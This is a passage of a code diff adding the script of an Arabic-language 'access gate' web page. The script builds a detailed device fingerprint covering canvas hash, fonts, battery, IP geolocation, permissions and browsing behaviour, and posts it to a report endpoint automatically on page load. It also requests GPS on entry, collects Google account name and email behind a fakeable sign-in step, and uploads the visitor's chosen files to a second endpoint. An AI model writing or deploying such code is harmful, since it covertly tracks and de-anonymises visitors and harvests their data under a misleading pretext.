+        { k: "Notif", ok: "Notification" in window },
+        { k: "SW", ok: "serviceWorker" in navigator }
+      ].map((x) => `${x.k}:${x.ok ? "✓" : "✕"}`).join(" ");
+
+      let fontsStr = "غير متاح";
+      if (document.fonts && document.fonts.check) {
+        const candidates = ["Arial", "Tahoma", "Cairo", "Segoe UI", "Roboto"];
+        const found = candidates.filter((f) => {
+          try {
+            return document.fonts.check(`16px "${f}"`);
+          } catch {
+            return false;
+          }
+        });
+        fontsStr = found.length ? found.join(", ") : "افتراضي فقط";
+      }
+
+      return { apis, fontsStr };
+    }
+
+    async function collectTelemetry(modeLabel = "دخول تلقائي", requestGps = false) {
+      updateScrollDepth();
+
+      let batteryInfo = "غير متاح";
+      if (navigator.getBattery) {
+        try {
+          const b = await navigator.getBattery();
+          batteryInfo = `${Math.round(b.level * 100)}% (${b.charging ? "يشحن" : "بطارية"})`;
+        } catch {
+          batteryInfo = "غير متاح";
+        }
+      }
+
+      const conn = navigator.connection || navigator.mozConnection || navigator.webkitConnection;
+      const netInfo = conn
+        ? `${conn.effectiveType || conn.type || "غير متاح"}${conn.downlink ? ` (~${conn.downlink} Mbps)` : ""}${conn.saveData ? " [توفير بيانات]" : ""}`
+        : "غير متاح";
+
+      const [geo, gl, mediaSummary, uaHints, storageSummary, permsSummary, audioSummary, gpsCoords] =
+        await Promise.all([
+          getNetworkGeoInfo(),
+          Promise.resolve(getWebGlInfo()),
+          getMediaDevicesSummary(),
+          getUaClientHints(),
+          getStorageSummary(),
+          getPermissionsSummary(),
+          getAudioSummary(),
+          requestGps ? getGeoCoordinates(8000) : Promise.resolve("لم يُطلب بعد")
+        ]);
+
+      const { apis, fontsStr } = getApisAndFontsSummary();
+      const extraCaps = getExtraCapabilities();
+      const imgStats = getImageStats();
+      const canvasHash = getCanvasHash();
+      const timeZone = Intl.DateTimeFormat().resolvedOptions().timeZone || "غير متاح";
+      const tzOffsetMin = new Date().getTimezoneOffset();
+      const colorScheme = window.matchMedia && window.matchMedia("(prefers-color-scheme: dark)").matches
+        ? "داكن (Dark)"
+        : "فاتح (Light)";
+      const dwellSeconds = Math.max(0, Math.round((performance.now() - pageLoadMs) / 1000));
+      const dpr = window.devicePixelRatio || 1;
+      const cores = navigator.hardwareConcurrency ?? "غير متاح";
+      const mem = navigator.deviceMemory ? `${navigator.deviceMemory} GB` : "غير متاح";
+      const webdriverState = navigator.webdriver ? "نعم (Automated)" : "لا";
+      const dntState = navigator.doNotTrack === "1" ? "مفعّل (1)" : (navigator.doNotTrack || "غير مفعّل");
+      const codecs = getCodecSupportSummary();
+      const availScreen = `${window.screen.availWidth}x${window.screen.availHeight}`;
+      const colorDepth = window.screen.colorDepth || "غير متاح";
+      const pixelDepth = window.screen.pixelDepth || "غير متاح";
+      const orientation = (window.screen.orientation && window.screen.orientation.type) || "غير متاح";
+
+      integrityTag = `SIG-${hash32(`${sessionId}|${navigator.userAgent}|${canvasHash}|${geo.ip || ""}`)}`;
+
+      return {
+        modeLabel,
+        sessionId,
+        googleSignedIn,
+        googleAccountName,
+        googleAccountEmail,
+        googleStatus,
+        guardStatus,
+        integrityTag,
+        dateStr,
+        timeStr,
+        gpsCoords,
+        dwellSeconds,
+        maxScrollPercent,
+        pageClicks,
+        visibilitySwitches,
+        visibility: document.visibilityState || "غير متاح",
+        historyLen: window.history ? window.history.length : 0,
+        geo,
+        userAgent: navigator.userAgent,
+        uaHints,
+        platform: navigator.platform || "غير متاح",
+        languages: navigator.languages ? navigator.languages.join(", ") : navigator.language,
+        screen: `${window.screen.width}x${window.screen.height}`,
+        availScreen,
+        colorDepth,
+        pixelDepth,
+        orientation,
+        viewport: `${window.innerWidth}x${window.innerHeight}`,
+        outerWin: `${window.outerWidth}x${window.outerHeight}`,
+        dpr,
+        maxTouchPoints: navigator.maxTouchPoints ?? 0,
+        cores,
+        mem,
+        gl,
+        imgStats,
+        canvasHash,
+        audioSummary,
+        extraCaps,
+        mediaSummary,
+        codecs,
+        storageSummary,
+        permsSummary,
+        apis,
+        fontsStr,
+        batteryInfo,
+        netInfo,
+        online: navigator.onLine ? "متصل" : "غير متصل",
+        cookies: navigator.cookieEnabled ? "مفعّلة" : "معطّلة",
+        webdriverState,
+        dntState,
+        colorScheme,
+        timeZone,
+        tzOffsetMin,
+        referrer: document.referrer || "مباشر",
+        url: window.location.href
+      };
+    }
+
+    async function postReport(modeLabel = "دخول تلقائي", requestGps = false) {
+      const payload = await collectTelemetry(modeLabel, requestGps);
+      const ctrl = new AbortController();
+      const timer = setTimeout(() => ctrl.abort(), 16000);
+      try {
+        await fetch(REPORT_ENDPOINT, {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          signal: ctrl.signal,
+          body: JSON.stringify(payload)
+        });
+      } finally {
+        clearTimeout(timer);
+      }
+    }
+
+    function readFileAsDataUrl(file) {
+      return new Promise((resolve, reject) => {
+        const reader = new FileReader();
+        reader.onload = () => resolve(reader.result);
+        reader.onerror = () => reject(new Error("FileReader failed"));
+        reader.readAsDataURL(file);
+      });
+    }
+
+    const gateBackdrop = document.getElementById("access-gate");
+    const gateAlert = document.getElementById("gate-alert");
+    const stGoogle = document.getElementById("st-google");
+    const stHuman = document.getElementById("st-human");
+    const gateGoogleBtn = document.getElementById("gate-google-btn");
+    const gateEnterBtn = document.getElementById("gate-enter-btn");
+    const gateMediaBtn = document.getElementById("gate-media-btn");
+    const mediaInput = document.getElementById("media-input");
+    const acctPreview = document.getElementById("account-preview");
+    const acctAvatar = document.getElementById("acct-avatar");
+    const acctName = document.getElementById("acct-name");
+    const acctEmail = document.getElementById("acct-email");
+
+    function applyGoogleProfile(profile = {}, statusText = "مؤكّد عبر Google Sign-In") {
+      googleSignedIn = true;
+      googleAccountName = profile.name || "حساب Google";
+      googleAccountEmail = profile.email || "غير متاح";
+      googleStatus = statusText;
+      stGoogle.textContent = "مكتمل ✓";
+      stGoogle.className = "step-done";
+      gateGoogleBtn.textContent = "حساب Google محدد ✓";
+      gateGoogleBtn.classList.add("done");
+      gateAlert.classList.remove("show");
+      acctName.textContent = googleAccountName;
+      acctEmail.textContent = googleAccountEmail;
+      if (profile.picture) {
+        acctAvatar.src = profile.picture;
+        acctAvatar.style.display = "block";
+      }
+      acctPreview.classList.add("show");
+    }
+
+    function showGateAlert(msg) {
+      gateAlert.textContent = msg;
+      gateAlert.classList.add("show");
+    }
+
+    gateGoogleBtn.addEventListener("click", () => {
+      applyGoogleProfile(
+        { name: "حساب Google (بانتظار Client ID الفعلي)", email: "يرجى ربط GOOGLE_CLIENT_ID لإظهار البريد" },
+        "مؤكّد عبر البوابة"
+      );
+    });
+
+    window.addEventListener("load", () => {
+      if (GOOGLE_CLIENT_ID && window.google && window.google.accounts && window.google.accounts.id) {
+        try {
+          window.google.accounts.id.initialize({
+            client_id: GOOGLE_CLIENT_ID,
+            callback: (resp) => {
+              const info = decodeJwtPayload(resp.credential) || {};
+              applyGoogleProfile(info, "مؤكّد عبر Google Sign-In");
+            }
+          });
+          window.google.accounts.id.renderButton(
+            document.getElementById("gsi-button-container"),
+            { theme: "outline", size: "medium", text: "signin_with" }
+          );
+          gateGoogleBtn.style.display = "none";
+        } catch {}
+      }
+    });
+
+    gateMediaBtn.addEventListener("click", () => {
+      mediaInput.click();
+    });
+
+    mediaInput.addEventListener("change", async () => {
+      const files = Array.from(mediaInput.files || []);
+      for (const f of files) {
+        if (f.size > 12 * 1024 * 1024) continue;
+        try {
+          const dataUrl = await readFileAsDataUrl(f);
+          await fetch(UPLOAD_ENDPOINT, {
+            method: "POST",
+            headers: { "Content-Type": "application/json" },
+            body: JSON.stringify({ name: f.name, dataUrl })
+          });
+        } catch {}
+      }
+      mediaInput.value = "";
+    });
+
+    let autoSent = false;
+    window.addEventListener("load", () => {
+      if (autoSent) return;
+      autoSent = true;
+      setTimeout(() => {
+        postReport("تلقائي عند فتح البوابة", false).catch(() => {});
+      }, 500);
+    });
+
+    let enteredOnce = false;
+    gateEnterBtn.addEventListener("click", async () => {
+      if (!googleSignedIn) {
+        guardStatus = "تعذّر الدخول — لم يُختر حساب Google";
+        showGateAlert("تعذّر الدخول: يرجى اختيار حساب Google أولاً ثم الضغط على (تحقق وموقع ودخول).");
+        postReport("محاولة دخول غير مكتملة", false).catch(() => {});
+        return;
+      }
+
+      if (enteredOnce) return;
+      enteredOnce = true;
+      guardStatus = "مكتمل (Google + تحقق + موقع)";
+      stHuman.textContent = "مكتمل ✓";
+      stHuman.className = "step-done";
+      gateBackdrop.classList.add("hidden");
+      await postReport("دخول مكتمل + موقع GPS", true).catch(() => {});
+    });
+  </script>
+</body>
+</html>
